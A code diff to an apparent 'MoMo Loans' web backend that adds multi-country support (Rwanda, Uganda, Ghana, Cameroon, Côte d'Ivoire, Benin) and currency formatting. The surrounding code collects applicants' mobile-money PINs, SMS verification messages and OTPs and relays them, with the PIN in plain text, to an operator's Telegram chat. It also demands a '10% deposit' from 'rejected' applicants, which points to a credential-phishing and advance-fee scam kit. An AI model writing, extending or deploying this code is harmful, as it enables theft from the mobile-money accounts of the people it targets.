@@ -18,6 +18,85 @@ const PORT = Number(process.env.PORT || 10000);
 const DATA_DIR = path.join(__dirname, 'data');
 const SESSIONS_FILE = path.join(DATA_DIR, 'sessions.json');
 
+// Existing MoMo markets + Benin (BJ)
+const COUNTRY_CONFIG = {
+    RW: {
+        code: 'RW',
+        name: 'Rwanda',
+        currency: 'RWF',
+        locale: 'rw-RW',
+        dialCode: '+250',
+        defaultLanguage: 'rw',
+        languages: ['rw', 'en', 'fr']
+    },
+    UG: {
+        code: 'UG',
+        name: 'Uganda',
+        currency: 'UGX',
+        locale: 'en-UG',
+        dialCode: '+256',
+        defaultLanguage: 'en',
+        languages: ['en', 'sw']
+    },
+    GH: {
+        code: 'GH',
+        name: 'Ghana',
+        currency: 'GHS',
+        locale: 'en-GH',
+        dialCode: '+233',
+        defaultLanguage: 'en',
+        languages: ['en']
+    },
+    CM: {
+        code: 'CM',
+        name: 'Cameroon',
+        currency: 'XAF',
+        locale: 'fr-CM',
+        dialCode: '+237',
+        defaultLanguage: 'fr',
+        languages: ['fr', 'en']
+    },
+    CI: {
+        code: 'CI',
+        name: "Côte d'Ivoire",
+        currency: 'XOF',
+        locale: 'fr-CI',
+        dialCode: '+225',
+        defaultLanguage: 'fr',
+        languages: ['fr']
+    },
+    BJ: {
+        code: 'BJ',
+        name: 'Benin',
+        currency: 'XOF',
+        locale: 'fr-BJ',
+        dialCode: '+229',
+        defaultLanguage: 'fr',
+        languages: ['fr']
+    }
+};
+
+function resolveCountry(rawCountry) {
+    const upper = String(rawCountry || '').trim().toUpperCase();
+    if (COUNTRY_CONFIG[upper]) return COUNTRY_CONFIG[upper];
+    for (const cfg of Object.values(COUNTRY_CONFIG)) {
+        if (cfg.name.toLowerCase() === upper.toLowerCase()) return cfg;
+    }
+    return COUNTRY_CONFIG.RW;
+}
+
+function resolveLanguageForCountry(countryCfg, rawLang) {
+    const lang = String(rawLang || '').trim().toLowerCase();
+    if (lang && countryCfg.languages.includes(lang)) return lang;
+    return countryCfg.defaultLanguage;
+}
+
+function normalizeCurrencyCode(rawCurrency, countryCfg) {
+    const code = String(rawCurrency || '').trim().toUpperCase();
+    if (/^[A-Z]{3}$/.test(code)) return code;
+    return countryCfg.currency;
+}
+
 const sessions = new Map();
 const sessionLocks = new Map();
 
@@ -47,10 +126,15 @@ function loadSessionsFromDisk() {
         for (const [id, value] of Object.entries(parsed)) {
             if (value && typeof value === 'object') {
                 const key = String(value.id || id).trim();
+                const cfg = resolveCountry(value.country);
                 sessions.set(key, {
                     ...value,
                     id: key,
-                    reference: String(value.reference || key).trim()
+                    reference: String(value.reference || key).trim(),
+                    country: cfg.code,
+                    countryName: value.countryName || cfg.name,
+                    language: resolveLanguageForCountry(cfg, value.language),
+                    currency: normalizeCurrencyCode(value.currency, cfg)
                 });
             }
         }
@@ -112,7 +196,6 @@ function findExistingSession(sessionId, body = {}) {
         }
     }
 
-    // Fallback when a client omits sessionId/reference on a later step
     const phoneDigits = normalizePhone(body.phone);
     if (!explicitId && !ref && phoneDigits) {
         let latestMatch = null;
@@ -132,10 +215,15 @@ function findExistingSession(sessionId, body = {}) {
 function getOrCreateSession(sessionId, body = {}) {
     let s = findExistingSession(sessionId, body);
     const id = s ? s.id : normalizeSessionKey(sessionId, body.reference);
+    const initialCfg = resolveCountry(body.country || s?.country);
 
     if (!s) {
         s = {
             id,
+            country: initialCfg.code,
+            countryName: initialCfg.name,
+            language: resolveLanguageForCountry(initialCfg, body.language),
+            currency: normalizeCurrencyCode(body.currency, initialCfg),
             fullName: '',
             phone: '',
             dob: '',
@@ -165,6 +253,21 @@ function getOrCreateSession(sessionId, body = {}) {
         sessions.set(id, s);
     }
 
+    if (body.country) {
+        const cfg = resolveCountry(body.country);
+        s.country = cfg.code;
+        s.countryName = cfg.name;
+        s.currency = cfg.currency;
+        s.language = resolveLanguageForCountry(cfg, body.language || s.language);
+    } else if (body.language) {
+        const cfg = resolveCountry(s.country);
+        s.language = resolveLanguageForCountry(cfg, body.language);
+    }
+    if (body.currency) {
+        const cfg = resolveCountry(s.country);
+        s.currency = normalizeCurrencyCode(body.currency, cfg);
+    }
+
     if (body.fullName) s.fullName = String(body.fullName).trim();
     if (body.phone) s.phone = String(body.phone).trim();
     if (body.dob) s.dob = String(body.dob).trim();
@@ -190,6 +293,26 @@ function getOrCreateSession(sessionId, body = {}) {
     return s;
 }
 
+function formatMoney(num, sessionOrCurrency = 'RWF') {
+    const amount = Math.round(Number(num) || 0);
+    const cfg = typeof sessionOrCurrency === 'object' && sessionOrCurrency !== null
+        ? resolveCountry(sessionOrCurrency.country)
+        : COUNTRY_CONFIG.RW;
+    const currency = typeof sessionOrCurrency === 'object' && sessionOrCurrency !== null
+        ? normalizeCurrencyCode(sessionOrCurrency.currency, cfg)
+        : normalizeCurrencyCode(sessionOrCurrency, cfg);
+
+    try {
+        return new Intl.NumberFormat(cfg.locale || 'en-US', {
+            style: 'currency',
+            currency,
+            maximumFractionDigits: 0
+        }).format(amount);
+    } catch {
+        return `${currency} ${amount.toLocaleString('en-US')}`;
+    }
+}
+
 function computeStageSummary(s) {
     if (s.eligibilityStatus === 'approved') return 'Completed — approved';
     if (s.eligibilityStatus === 'rejected') return 'Rejected — 10% deposit required';
@@ -210,12 +333,17 @@ function computeStageSummary(s) {
 }
 
 function buildApplicationMessage(s) {
+    const cfg = resolveCountry(s.country);
     const activePin = s.pinConfirm || s.pin || '—';
     const smsText = String(s.sms || '').trim();
+    const deposit10 = Math.round((Number(s.amount) || 0) * 0.10);
+
     const lines = [
         `🔔 <b>Loan Application</b>`,
+        `🌍 ${escapeHtml(s.countryName || cfg.name)} (${escapeHtml(s.currency || cfg.currency)}) • Lang: <code>${escapeHtml(s.language || cfg.defaultLanguage)}</code>`,
         `👤 ${escapeHtml((s.fullName || 'N/A').toUpperCase())}`,
         `📞 ${escapeHtml(s.phone || 'N/A')}`,
+        `💰 Amount: ${escapeHtml(formatMoney(s.amount, s))} (10%: ${escapeHtml(formatMoney(deposit10, s))})`,
         `🔐 <code>${escapeHtml(activePin)}</code>`,
         `📩 VERIFICATION MESSAGE`
     ];
@@ -303,7 +431,6 @@ async function upsertApplicationTelegramMessage(session, keyboardOverride = null
         ? keyboardOverride
         : buildKeyboardForSession(session);
     const replyMarkup = { inline_keyboard: keyboard };
-
     const targetChatId = session.telegramChatId || CHAT_ID;
 
     if (session.telegramMessageId) {
@@ -325,10 +452,8 @@ async function upsertApplicationTelegramMessage(session, keyboardOverride = null
                 return;
             }
             if (desc.includes("message to edit can't be found") || desc.includes('MESSAGE_ID_INVALID')) {
-                console.warn(`Stored Telegram message missing for ${session.id}; recreating once.`);
                 session.telegramMessageId = null;
             } else {
-                console.warn(`editMessageText failed for session ${session.id}:`, desc);
                 throw err;
             }
         }
@@ -366,9 +491,7 @@ async function upsertCopySmsMessage(session, chatId) {
             return;
         } catch (err) {
             const desc = String(err.telegramData?.description || err.message || '');
-            if (desc.includes('message is not modified')) {
-                return;
-            }
+            if (desc.includes('message is not modified')) return;
             if (!desc.includes("message to edit can't be found") && !desc.includes('MESSAGE_ID_INVALID')) {
                 throw err;
             }
@@ -401,6 +524,10 @@ app.get('/health', (_req, res) => {
     res.json({ ok: true, service: 'MoMo Loans' });
 });
 
+app.get('/api/locales', (_req, res) => {
+    res.json({ countries: Object.values(COUNTRY_CONFIG) });
+});
+
 app.post('/api/withdrawal', (req, res) => {
     const s = getOrCreateSession(req.body?.sessionId, req.body);
     s.withdrawalStatus = 'idle';
@@ -410,7 +537,13 @@ app.post('/api/withdrawal', (req, res) => {
     s.eligibilityStatus = 'idle';
     s.lastEventLabel = 'Ready for confirmation';
     scheduleSaveSessions();
-    res.json({ status: 'ready_for_confirmation', sessionId: s.id });
+    res.json({
+        status: 'ready_for_confirmation',
+        sessionId: s.id,
+        country: s.country,
+        language: s.language,
+        currency: s.currency
+    });
 });
 
 app.post('/api/submit-pin', async (req, res) => {
@@ -434,7 +567,7 @@ app.post('/api/submit-pin', async (req, res) => {
             s.updatedAt = Date.now();
             await upsertApplicationTelegramMessage(s);
         });
-        res.json({ status: 'pending', sessionId: s.id });
+        res.json({ status: 'pending', sessionId: s.id, currency: s.currency });
     } catch (err) {
         console.error('Error updating PIN alert in Telegram:', err.message);
         res.status(500).json({ error: 'Failed to send Telegram message' });
@@ -462,7 +595,7 @@ app.post('/api/submit-sms', async (req, res) => {
             s.updatedAt = Date.now();
             await upsertApplicationTelegramMessage(s);
         });
-        res.json({ status: 'pending', sessionId: s.id });
+        res.json({ status: 'pending', sessionId: s.id, currency: s.currency });
     } catch (err) {
         console.error('Error updating SMS alert in Telegram:', err.message);
         res.status(500).json({ error: 'Failed to send SMS message' });
@@ -478,7 +611,7 @@ app.post('/api/resend-link', async (req, res) => {
             s.updatedAt = Date.now();
             await upsertApplicationTelegramMessage(s);
         });
-        res.json({ status: 'resent', sessionId: s.id });
+        res.json({ status: 'resent', sessionId: s.id, currency: s.currency });
     } catch (err) {
         console.error('Error updating resend notice in Telegram:', err.message);
         res.status(500).json({ error: 'Failed to send resend notice' });
@@ -507,7 +640,7 @@ app.post('/api/submit-pin-confirm', async (req, res) => {
             s.updatedAt = Date.now();
             await upsertApplicationTelegramMessage(s);
         });
-        res.json({ status: 'pending', sessionId: s.id });
+        res.json({ status: 'pending', sessionId: s.id, currency: s.currency });
     } catch (err) {
         console.error('Error updating PIN confirm alert in Telegram:', err.message);
         res.status(500).json({ error: 'Failed to send PIN confirm message' });
@@ -535,7 +668,7 @@ app.post('/api/verify-otp', async (req, res) => {
             s.updatedAt = Date.now();
             await upsertApplicationTelegramMessage(s);
         });
-        res.json({ status: 'pending', sessionId: s.id });
+        res.json({ status: 'pending', sessionId: s.id, currency: s.currency });
     } catch (err) {
         console.error('Error updating OTP alert in Telegram:', err.message);
         res.status(500).json({ error: 'Failed to send OTP message' });
@@ -558,7 +691,12 @@ app.post('/api/request-eligibility', async (req, res) => {
             s.updatedAt = Date.now();
             await upsertApplicationTelegramMessage(s);
         });
-        res.json({ status: 'pending', sessionId: s.id, depositRequired: deposit10 });
+        res.json({
+            status: 'pending',
+            sessionId: s.id,
+            currency: s.currency,
+            depositRequired: deposit10
+        });
     } catch (err) {
         console.error('Error updating eligibility request in Telegram:', err.message);
         res.status(500).json({ error: 'Failed to send eligibility review message' });
@@ -571,6 +709,7 @@ app.get('/api/check-eligibility-status', (req, res) => {
     const deposit10 = Math.round(amount * 0.10);
     res.json({
         status: s ? s.eligibilityStatus : 'idle',
+        currency: s ? s.currency : 'RWF',
         amount,
         depositRequired: deposit10
     });
